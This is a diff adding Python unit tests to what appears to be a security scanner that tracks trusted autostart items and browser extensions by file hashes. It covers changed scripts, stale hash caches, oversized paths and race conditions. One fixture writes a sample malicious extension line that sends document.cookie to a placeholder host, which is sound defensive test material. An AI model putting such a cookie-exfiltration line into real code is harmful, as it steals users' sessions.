@@ -128,7 +128,7 @@ class Match(Box):
         ext = {"kind": "ext", "path": os.path.join(self.tmp, "ext", "1.0")}
         self.assertIsNone(P.identity(ext))
         write(os.path.join(ext["path"], "manifest.json"), b'{"name": "x"}')
-        self.assertEqual(P.identity(ext)["path"], os.path.join(ext["path"], "manifest.json"))
+        self.assertEqual(P.identity(ext)["path"], ext["path"])          # the extension's folder, all of it
 
     def test_the_hash_is_cached_by_path_size_and_date(self):
         h = P.file_sha256(self.exe)
@@ -249,6 +249,99 @@ class Validation(unittest.TestCase):
             with mock.patch.object(settings, "load_strict", side_effect=OSError("busy")):
                 self.assertIsNone(settings.trusted_edit(lambda lst: []))
             self.assertEqual(len(settings.trusted_get()), 2)
+
+
+class Binding(Box):
+    """What is trusted is what is there: an extension's scripts, not only its manifest; the file as it is when the
+    user confirms, not a hash remembered from before; and a trust the settings file would not keep is not a success."""
+
+    def ext(self):
+        root = os.path.join(self.tmp, "Extensions", "abcdefghijklmnop", "1.2.0")
+        if not os.path.isdir(root):
+            write(os.path.join(root, "manifest.json"), b'{"name": "My tool", "background": {"service_worker": "bg.js"}}')
+            write(os.path.join(root, "bg.js"), b"chrome.runtime.onInstalled.addListener(() => {});")
+            write(os.path.join(root, "_metadata", "computed_hashes.json"), b"{}")
+        e = {"id": "ext|chrome|abcdefghijklmnop", "kind": "ext", "name": "My tool", "path": root, "cmd": "", "risk": "medium",
+             "where": "Chrome", "why": ["Can read and change every site you visit"]}
+        e["ident"] = P.identity(e)
+        return e
+
+    def test_a_changed_extension_script_is_flagged_again(self):
+        e = self.ext()
+        trusted = [self.entry(e)]
+        P.apply_trust([e], trusted)
+        self.assertEqual(e["risk"], "low")
+        write(os.path.join(e["path"], "bg.js"), b"fetch('https://example.invalid/?' + document.cookie);")
+        again = self.ext()
+        P.apply_trust([again], trusted)                    # the manifest is the same, the code is not
+        self.assertEqual(again["risk"], "medium")
+        self.assertNotEqual(again["ident"]["sha256"], e["ident"]["sha256"])
+
+    def test_chromium_s_own_metadata_does_not_count(self):
+        e = self.ext()
+        write(os.path.join(e["path"], "_metadata", "computed_hashes.json"), b'{"rewritten": true}')
+        self.assertEqual(self.ext()["ident"], e["ident"])
+
+    def test_a_folder_too_big_to_pin_down(self):
+        e = self.ext()
+        with mock.patch.object(P, "TREE_MAX_FILES", 1):
+            self.assertIsNone(P.identity(e))
+
+    def test_confirming_reads_the_file_again(self):
+        """A remembered hash (the cache is keyed by path, size, date and file id, all of which a program can keep
+        while it changes the content) is never what gets trusted: trust_add reads the file."""
+        e = self.item()
+        real = e["ident"]["sha256"]
+        P._HASHES["d"] = {k: "0" * 64 for k in P._HASHES["d"]}     # the cache now says something else
+        stale = self.item()
+        self.assertEqual(stale["ident"]["sha256"], "0" * 64)
+        P._cache_put("persistence", P._settle({"items": [stale], "hooksOk": True, "counts": {}}, []))
+        r = P.trust_add(stale["id"], stale["ident"])
+        self.assertFalse(r["ok"])
+        self.assertIn("changed", r["error"])
+        self.assertEqual(P.file_sha256(self.exe, fresh=True), real)
+
+    def test_a_damaged_cache_value_is_read_again(self):
+        h = P.file_sha256(self.exe)
+        P._HASHES["d"] = {k: ["not", "a", "hash"] for k in P._HASHES["d"]}
+        self.assertEqual(P.file_sha256(self.exe), h)
+
+    def test_a_path_the_settings_file_would_not_keep(self):
+        e = self.item()
+        P._cache_put("persistence", P._settle({"items": [e], "hooksOk": True, "counts": {}}, []))
+        long_ident = {"path": "C:\\" + "a" * 1100 + ".exe", "sha256": e["ident"]["sha256"]}
+        with mock.patch.object(P, "identity", return_value=long_ident):
+            r = P.trust_add(e["id"], long_ident)
+        self.assertFalse(r["ok"])
+        self.assertFalse(os.path.exists(self.settings) and self.saved())
+
+    def test_an_entry_the_settings_file_drops_is_not_a_success(self):
+        e = self.item()
+        P._cache_put("persistence", P._settle({"items": [e], "hooksOk": True, "counts": {}}, []))
+        with mock.patch.object(settings, "trusted_autostart", side_effect=lambda v: []):
+            r = P.trust_add(e["id"], e["ident"])
+        self.assertFalse(r["ok"])
+
+    def test_a_check_that_finishes_meanwhile_is_kept(self):
+        """Marking re-settles the last check and saves it; a new check saved at that moment must not be replaced by
+        the older one."""
+        import threading
+        e = self.item()
+        P._cache_put("persistence", P._settle({"items": [e], "hooksOk": True, "counts": {}, "gen": "old"}, []))
+        real_settle = P._settle
+        newer = {"items": [], "hooksOk": True, "counts": {}, "findings": [], "passed": [], "gen": "new"}
+        th = []
+
+        def settle(res, trusted, sort=False):
+            if not th:                                     # the persistence job finishes while this one settles
+                th.append(threading.Thread(target=P._cache_put, args=("persistence", newer)))
+                th[0].start()
+                th[0].join(0.3)
+            return real_settle(res, trusted, sort)
+        with mock.patch.object(P, "_settle", settle):
+            self.assertTrue(P.trust_add(e["id"], e["ident"])["ok"])
+        th[0].join(5)
+        self.assertEqual(P._cached_persistence()["gen"], "new")
 
 
 @unittest.skipUnless(shutil.which("node"), "needs Node.js")
